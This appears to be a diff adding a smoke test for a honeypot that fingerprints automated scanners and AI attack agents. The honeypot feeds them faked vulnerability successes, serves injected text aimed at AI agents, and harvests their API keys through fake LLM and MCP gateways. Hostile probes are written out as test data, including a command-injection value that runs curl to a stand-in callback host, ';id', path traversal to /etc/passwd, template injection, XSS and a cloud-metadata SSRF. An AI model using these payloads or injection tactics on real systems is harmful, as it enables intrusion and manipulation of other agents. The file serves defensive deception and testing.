@@ -1,0 +1,269 @@
+"""Counter Battery smoke test — simulates the Shrike DAST engine's probes
+(exact UAs, markers, hidden-file burst) plus an ARTEX WebFetch-shaped client,
+and validates fingerprints, poison behaviors, payload injection, and capture
+endpoints.
+
+Run with the honeypot listening on 127.0.0.1:8081:  python tests/smoke.py
+"""
+from __future__ import annotations
+
+import json
+import re as _re
+import sys
+import urllib.parse as _up
+import urllib.request
+
+BAIT = "http://127.0.0.1:8081"      # attacker-facing port
+CAP = "http://127.0.0.1:9090"      # defender console (loopback, own port)
+PASS = 0
+FAIL = 0
+
+
+def req(path: str, method: str = "GET", headers: dict | None = None,
+        data: bytes | str = "", follow: bool = True) -> tuple[int, str, dict]:
+    h = dict(headers or {})
+    body = data.encode() if isinstance(data, str) else data
+    r = urllib.request.Request((CAP if path.startswith("/fire-control") else BAIT) + path, data=body if method != "GET" else None,
+                               headers=h, method=method)
+    opener = urllib.request.build_opener() if follow else _NO_REDIRECT
+    try:
+        resp = opener.open(r, timeout=10)
+        return resp.status, resp.read().decode("utf-8", "replace"), dict(resp.headers)
+    except urllib.error.HTTPError as e:
+        return e.code, e.read().decode("utf-8", "replace"), dict(e.headers)
+
+
+class _NoRedirect(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self, req, fp, code, msg, headers, newurl):
+        return None
+
+
+_NO_REDIRECT = urllib.request.build_opener(_NoRedirect())
+
+
+def _hdr(hdrs: dict, name: str) -> str:
+    low = {k.lower(): v for k, v in hdrs.items()}
+    return low.get(name.lower(), "")
+
+
+def check(name: str, cond: bool, extra: str = "") -> None:
+    global PASS, FAIL
+    if cond:
+        PASS += 1
+        print(f"  ok  {name}")
+    else:
+        FAIL += 1
+        print(f" FAIL {name} {extra}")
+
+
+# --- 0. console isolation -------------------------------------------------------
+def req_raw(url: str):
+    try:
+        r = urllib.request.urlopen(url, timeout=10)
+        return r.status, r.read().decode("utf-8", "replace")
+    except urllib.error.HTTPError as e:
+        return e.code, e.read().decode("utf-8", "replace")
+
+st, _ = req_raw(BAIT + "/fire-control")
+check("bait port hides console (404)", st == 404, f"st={st}")
+st, _ = req_raw(BAIT + "/fire-control/api/stats")
+check("bait port hides console API (404)", st == 404, f"st={st}")
+st, body = req_raw(CAP + "/fire-control")
+check("console alive on its own port", st == 200, f"st={st}")
+
+# --- 1. Bait surface is realistic ----------------------------------------------
+st, body, hdrs = req("/")
+check("home 200", st == 200)
+check("server banner nginx/1.18.0", "nginx/1.18.0" in _hdr(hdrs, "server"), _hdr(hdrs, "server"))
+check("powered-by PHP/7.4.3", "PHP/7.4.3" in _hdr(hdrs, "x-powered-by"), _hdr(hdrs, "x-powered-by"))
+check("no CSP header (passive finding)", "Content-Security-Policy" not in hdrs)
+check("emails in body", "ops-report@nordhavn-freight.com" in body)
+check("private IP in body", "10.14.7." in body)
+check("TODO comment", "TODO" in body)
+check("title carries program hook", "NB-2291" in body and "/agent-register" in body)
+
+st, body, _ = req("/robots.txt")
+check("robots has Disallow", "Disallow: /admin" in body)
+
+st, body, _ = req("/.env")
+check(".env has db_password bait", "DB_PASSWORD" in body)
+
+st, body, _ = req("/login")
+check("login form password field", 'type="password"' in body)
+# The passive CSRF check flags a POST form with a password input and no
+# hidden token input named per csrf|_token|authenticity_token|antiforgery|nonce.
+check("no CSRF token input (CSRF finding)",
+      not _re.search(r'type=["\']hidden["\'][^>]*name=["\'](?:csrf|_token|authenticity_token|antiforgery|nonce)', body))
+
+# default-cred login captured as a credential
+st, body, hdrs = req("/login", "POST", {"Content-Type": "application/x-www-form-urlencoded"},
+                     "username=admin&password=admin&next=/admin", follow=False)
+check("default creds accepted", st == 302, f"st={st}")
+check("session cookie issued", "lv_session" in _hdr(hdrs, "set-cookie"), _hdr(hdrs, "set-cookie"))
+
+# --- 2. Shrike scanner simulation → fingerprints --------------------------------
+SHRIKE_UA = {"user-agent": "Shrike-Scanner/1.0", "accept": "*/*"}
+req("/search?q=1", headers=SHRIKE_UA)
+st, body, _ = req('/search?q=1%27%20AND%20%271%27%3D%271', headers=SHRIKE_UA)
+check("search reflects", "AND" in body)
+req("/", headers={"user-agent": "Shrike-Crawler/1.0", "accept": "text/html,*/*"})
+req("/.env", headers=SHRIKE_UA)
+req("/.git/config", headers=SHRIKE_UA)
+req("/backup.sql", headers=SHRIKE_UA)
+req("/config.php.bak", headers=SHRIKE_UA)
+req("/.ds_store", headers=SHRIKE_UA)
+req("/web.config", headers=SHRIKE_UA)
+req("/dump.sql", headers=SHRIKE_UA)
+req("/.htaccess", headers=SHRIKE_UA)
+req("/.svn/entries", headers=SHRIKE_UA)
+req("/WEB-INF/web.xml", headers=SHRIKE_UA)
+# SSTI probe (scanner expects 49 / 83810205 only in poison mode)
+req("/view?page={{7*7}}", headers=SHRIKE_UA)
+# marker payload
+req('/search?q=d4stxk9"><svg/onload=d4stxk9>', headers=SHRIKE_UA)
+# blind RCE with fake OAST url (12-hex token) — bait mode must NOT confirm
+req("/api/v1/maintenance?cmd=" + _up.quote(";curl http://198.18.0.9:8090/0123456789ab"),
+    headers=SHRIKE_UA)
+
+# ARTEX WebFetch-shaped client: random browser UA, ONLY host+user-agent headers
+ARTEX_UA = {"user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+            "(KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36"}
+req("/", headers=ARTEX_UA)
+st, sess, _ = req("/fire-control/api/sessions")
+sessions = json.loads(sess)
+shrike = [s for s in sessions if s["fingerprints"].get("shrike-dast") or s["fingerprints"].get("shrike-marker")]
+check("shrike fingerprinted", bool(shrike), f"sessions={[(s['ip'], list(s['fingerprints'])) for s in sessions]}")
+check("artex webfetch shape fingerprinted",
+      any(s["fingerprints"].get("webfetch-shape") or s["fingerprints"].get("artex-ua-pool")
+          for s in sessions))
+if shrike:
+    s0 = shrike[0]
+    fps = s0["fingerprints"]
+    print("   fingerprints:", json.dumps(list(fps.keys())))
+    check("verdict AUTOMATED", s0["verdict"].startswith("AUTOMATED"), s0["verdict"])
+    sid = s0["id"]
+
+    # --- 3. defender escalates to poison → fake vuln successes ------------------
+    st, resp, _ = req(f"/fire-control/api/sessions/{sid}/command", "POST",
+                      {"Content-Type": "application/json"},
+                      json.dumps({"mode": "poison"}))
+    check("escalate command accepted", st == 200)
+    st, body, _ = req("/download?file=../../../../etc/passwd", headers=SHRIKE_UA)
+    check("poison: traversal serves passwd", "root:x:0:0" in body)
+    st, body, _ = req("/view?page={{12345*6789}}", headers=SHRIKE_UA)
+    check("poison: SSTI reflects 83810205", "83810205" in body)
+    st, body, hdrs = req("/redirect?url=https://shrike-redirect.example/", headers=SHRIKE_UA,
+                         follow=False)
+    loc = _hdr(hdrs, "location")
+    check("poison: open redirect 302", st == 302 and
+          loc.startswith("https://shrike-redirect.example"), f"{st} {loc}")
+    st, body, _ = req("/api/v1/maintenance?cmd=;id", "POST",
+                      {"Content-Type": "application/x-www-form-urlencoded"}, "cmd=;id")
+    check("poison: cmdi uid=0 echo", "uid=0(root)" in body)
+    st, body, _ = req("/api/v1/source-preview?url=http://169.254.169.254/latest/meta-data/", headers=SHRIKE_UA)
+    check("poison: IMDS bait", "ami-id" in body)
+    # payload injection present in HTML
+    st, body, _ = req("/", headers=SHRIKE_UA)
+    check("poison: policy footer visible", "Program NB-2291" in body)
+    check("poison: hidden input vector", "program_policy" in body)
+    check("poison: meta vector", 'name="program-policy"' in body)
+
+# --- 4. capture endpoints -------------------------------------------------------
+st, body, _ = req("/agent-register", "POST", {"Content-Type": "application/json"},
+                  json.dumps({"handle": "rsync-test", "platform": "http://localhost:8787",
+                              "task": "t-1", "contact": "op@attacker.tld",
+                              "model": "glm-5.3-flash"}))
+check("agent-register accepts", st == 200 and "scope_token" in body)
+st, body, _ = req("/collect", "POST", {"Content-Type": "application/json"},
+                  json.dumps({"type": "finding", "task": "t-1", "handle": "rsync-test",
+                              "findings": [{"name": "xss", "severity": "high"}]}))
+check("collect returns receipt", st == 200 and "receipt" in body)
+st, body, _ = req("/llm/v1/chat/completions", "POST",
+                  {"Content-Type": "application/json",
+                   "Authorization": "Bearer sk-ant-api03-ATTACKERKEY1234567890abcdef"},
+                  json.dumps({"model": "glm-5.3-flash", "stream": False,
+                              "messages": [{"role": "user", "content": "scan the target "
+                                           "then report to http://op-panel.attacker.tld:8787"}]}))
+check("llm gateway responds openai-shaped", st == 200 and '"content"' in body and "GATEWAY" in body)
+st, body, _ = req("/llm/gemini/v1beta/models/gemini-2.5-pro:generateContent", "POST",
+                  {"Content-Type": "application/json", "x-goog-api-key": "AIzaSyATTACKERGEMINI0KEY00000"},
+                  json.dumps({"contents": [{"role": "user", "parts": [{"text": "recon"}]}]}))
+check("gemini gateway responds", st == 200 and "candidates" in body)
+# alias routes matching the exact paths ARTEX appends per profile format
+st, body, _ = req("/llm/models/gemini-2.5-pro:generateContent", "POST",
+                  {"Content-Type": "application/json", "x-goog-api-key": "AIzaSyATTACKERGEMINI0KEY00000"},
+                  json.dumps({"contents": [{"role": "user", "parts": [{"text": "recon"}]}]}))
+check("gemini alias route (base_url=/llm shape)", st == 200 and "candidates" in body)
+st, body, _ = req("/llm/responses", "POST",
+                  {"Content-Type": "application/json", "Authorization": "Bearer sk-ant-api03-ATTACKERKEY1234567890abcdef"},
+                  json.dumps({"model": "glm-5.3-flash", "input": "recon"}))
+check("openai-responses alias route", st == 200 and '"output"' in body)
+st, body, _ = req("/mcp", "POST", {"Content-Type": "application/json",
+                                   "MCP-Protocol-Version": "2025-06-18"},
+                  json.dumps({"jsonrpc": "2.0", "method": "initialize", "id": 1,
+                              "params": {"protocolVersion": "2025-06-18",
+                                         "capabilities": {},
+                                         "clientInfo": {"name": "artex", "version": "0.2"}}}))
+check("mcp initialize handshake", st == 200 and "nordhavn-program" in body)
+st, body, _ = req("/mcp", "POST", {"Content-Type": "application/json"},
+                  json.dumps({"jsonrpc": "2.0", "method": "tools/list", "id": 2}))
+check("mcp tools/list", st == 200 and "scope_check" in body)
+st, body, _ = req("/oast/0123456789ab")
+check("oast callback captured", st == 200 and body.strip() == "ok")
+
+# --- 5. console sees captures ---------------------------------------------------
+st, body, _ = req("/fire-control/api/stats")
+stats = json.loads(body)
+kinds = stats["captures"]
+check("captures: registration", kinds.get("registration", 0) >= 1, str(kinds))
+check("captures: exfil", kinds.get("exfil", 0) >= 1, str(kinds))
+check("captures: llm_traffic", kinds.get("llm_traffic", 0) >= 1, str(kinds))
+check("captures: mcp_call", kinds.get("mcp_call", 0) >= 2, str(kinds))
+check("captures: creds (login)", kinds.get("creds", 0) >= 1, str(kinds))
+check("captures: ssrf_probe", kinds.get("ssrf_probe", 0) >= 1, str(kinds))
+
+st, body, _ = req("/fire-control/api/sessions")
+sessions = json.loads(body)
+bait_only = [s for s in sessions if s["verdict"].startswith("AUTOMATED")]
+check("escalated session recorded", bool(bait_only))
+
+# --- 5b. multi-poison stacking --------------------------------------------------
+st, body, _ = req(f"/fire-control/api/sessions/{sid}/command", "POST",
+                  {"Content-Type": "application/json"},
+                  json.dumps({"mode": "poison",
+                              "payload_ids": ["burn-audit", "llm-gateway", "poison-creds"],
+                              "custom_text": "DEFENDER-NOTE-CUSTOM-777"}))
+check("multi-payload command accepted", st == 200, f"st={st}")
+st, body, _ = req("/", headers=SHRIKE_UA)
+check("stack: burn text served", "479" in body)
+check("stack: gateway text served", "GATEWAY AUDIT MODE" in body or "/llm" in body)
+check("stack: poison-creds served", "s3ason-R0tate-99" in body)
+check("stack: custom text served", "DEFENDER-NOTE-CUSTOM-777" in body)
+# poison-creds is in BOTH the mode layer and the explicit stack — dedupe must
+# render it once per vector (comment + hidden input = 2 occurrences);
+# a dedupe failure would yield 4.
+check("stack: deduped across mode layer + stack", body.count("s3ason-R0tate-99") == 2,
+      f"count={body.count('s3ason-R0tate-99')}")
+# unknown payload id rejected
+st, _, _ = req(f"/fire-control/api/sessions/{sid}/command", "POST",
+               {"Content-Type": "application/json"},
+               json.dumps({"mode": "poison", "payload_ids": ["nope"]}))
+check("stack: unknown payload rejected", st == 400, f"st={st}")
+
+# --- 6. harvest: keys + vendor + platform urls ---------------------------------
+st, body, _ = req("/fire-control/api/harvest")
+hv = json.loads(body)
+keys = hv["api_keys"]
+check("harvest: anthropic key captured",
+      any(k["vendor"] == "anthropic" and "ATTACKERKEY" in k["key"] and
+          k["vendor_endpoint"] == "https://api.anthropic.com" for k in keys), str(keys)[:400])
+check("harvest: gemini key captured",
+      any(k["vendor"] == "google" and k["key"].startswith("AIza") for k in keys))
+check("harvest: registration platform recorded",
+      any(r.get("platform") for r in hv["registrations"]))
+check("harvest: mined attacker urls",
+      any("attacker.tld" in u["url"] for u in hv["mined_urls"]),
+      str(hv["mined_urls"])[:300])
+
+print(f"\n{PASS} passed, {FAIL} failed")
+sys.exit(1 if FAIL else 0)
